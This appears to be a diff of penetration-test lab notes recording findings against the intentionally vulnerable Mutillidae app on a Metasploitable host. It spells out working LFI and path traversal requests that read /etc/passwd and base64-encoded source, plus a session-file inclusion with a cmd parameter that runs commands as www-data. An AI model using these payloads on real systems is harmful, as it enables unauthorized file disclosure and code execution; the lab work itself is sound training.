@@ -526,8 +526,8 @@ Command conventions, placeholders and output file naming are in [🧭 phase-walk
 #### `WSTG-ATHZ-01` · `Secret administrative pages`
 
 - **Related questions:** `Qxx`
-- **URL / parameter:** `http://meta2/mutillidae/index.php?page=php://filter/convert.base64-encode/resource=idnex.php`
-- **Type and technique:** `LFI / Path traversal`
+- **URL / parameter:** `http://meta2/mutillidae/index.php?page=php://filter/convert.base64-encode/resource=index.php`
+- **Type and technique:** `LFI escalation`
 - **Flag / value:** `Secret pages exposed`
 - **Evidence**:
 ```
@@ -548,7 +548,32 @@ Command conventions, placeholders and output file naming are in [🧭 phase-walk
    		case "control-panel.php":
 ```
 
-Put here the other findings
+#### `WSTG-ATHZ-01` · `Data exfiltration`
+
+- **Related questions:** `Qxx`
+- **URL / parameter:**
+    - `GET /mutillidae/index.php?page=../../../etc/passwd HTTP/1.1`
+    - `POST /mutillidae/index.php?page=source-viewer.php HTTP/1.1`
+        - `page=../../../etc/passwd&phpfile=user-poll.php&source-file-viewer-php-submit-button=View+File`
+    - `POST /mutillidae/index.php?page=text-file-viewer.php HTTP/1.1`
+        - `textfile=../../../etc/passwd&text-file-viewer-php-submit-button=View+File`
+- **Type and technique:** `LFI / Path traversal`
+- **Flag / value:** `Passwords exposed`
+- **Evidence:**
+    ```text 
+    root:x:0:0:root:/root:/bin/bash daemon:x:1:1:daemon:/usr/sbin:/bin/sh bin:x:2:2:bin:/bin:/bin/sh sys:x:3:3:sys:/dev:/bin/sh sync:x:4:65534:sync:/bin:/bin/sync games:x:5:60:games:/usr/games:/bin/sh man:x:6:12:man:/var/cache/man:/bin/sh lp:x:7:7:lp:/var/spool/lpd:/bin/sh mail:x:8:8:mail:/var/mail:/bin/sh news:x:9:9:news:/var/spool/news:/bin/sh uucp:x:10:10:uucp:/var/spool/uucp:/bin/sh proxy:x:13:13:proxy:/bin:/bin/sh www-data:x:33:33:www-data:/var/www:/bin/sh backup:x:34:34:backup:/var/backups:/bin/sh list:x:38:38:Mailing List Manager:/var/list:/bin/sh irc:x:39:39:ircd:/var/run/ircd:/bin/sh gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/bin/sh nobody:x:65534:65534:nobody:/nonexistent:/bin/sh libuuid:x:100:101::/var/lib/libuuid:/bin/sh dhcp:x:101:102::/nonexistent:/bin/false syslog:x:102:103::/home/syslog:/bin/false klog:x:103:104::/home/klog:/bin/false sshd:x:104:65534::/var/run/sshd:/usr/sbin/nologin msfadmin:x:1000:1000:msfadmin,,,:/home/msfadmin:/bin/bash bind:x:105:113::/var/cache/bind:/bin/false postfix:x:106:115::/var/spool/postfix:/bin/false ftp:x:107:65534::/home/ftp:/bin/false postgres:x:108:117:PostgreSQL administrator,,,:/var/lib/postgresql:/bin/bash mysql:x:109:118:MySQL Server,,,:/var/lib/mysql:/bin/false tomcat55:x:110:65534::/usr/share/tomcat5.5:/bin/false distccd:x:111:65534::/:/bin/false user:x:1001:1001:just a user,111,,:/home/user:/bin/bash service:x:1002:1002:,,,:/home/service:/bin/bash telnetd:x:112:120::/nonexistent:/bin/false proftpd:x:113:65534::/var/run/proftpd:/bin/false statd:x:114:65534::/var/lib/nfs:/bin/false snmp:x:115:65534::/var/lib/snmp:/bin/false
+
+    ```
+
+#### `WSTG-ATHZ-01` · `OS command execution`
+
+- **Related questions:** `Qxx`
+- **URL / parameter:** `http://meta2/mutillidae/index.php?page=../../../var/lib/php5/sess_242bd7873ca3a9b736a0b1cc6a894ea0&cmd=id`
+- **Type and technique:** `OS command execution`
+- **Evidence:** 
+```
+showhints|s:1:"1";hints-enabled|s:27:"Enabled (1 - 5cr1pt K1dd1e)";security-level|s:1:"0";loggedin|s:4:"True";logged_in_user|s:30:"uid=33(www-data) gid=33(www-data) groups=33(www-data) ";logged_in_usersignature|s:5:"des ";uid|s:2:"19";is_admin|N;
+```
 
 #### `<WSTG-ID>` · `<Finding title>`
 
@@ -611,6 +636,7 @@ Put here the other findings
 - Black A, second part. Same here, it's assuming, first, that you have source files in recon, which is not true; and second, that input type is file, which will be missing text types pointing to command injections, as an example.
 - Block B. No, reduce. We don't wan't curl. It's way faster with BS.    
     - In case path traversal first attempt doesn't work, remember further techniques (like double encoding and url encoding) and check other differences (status and size)
+- Block D. **Really interesting**: raw data exfiltration. Which would be the main files to inspect here?
 
 ***
 
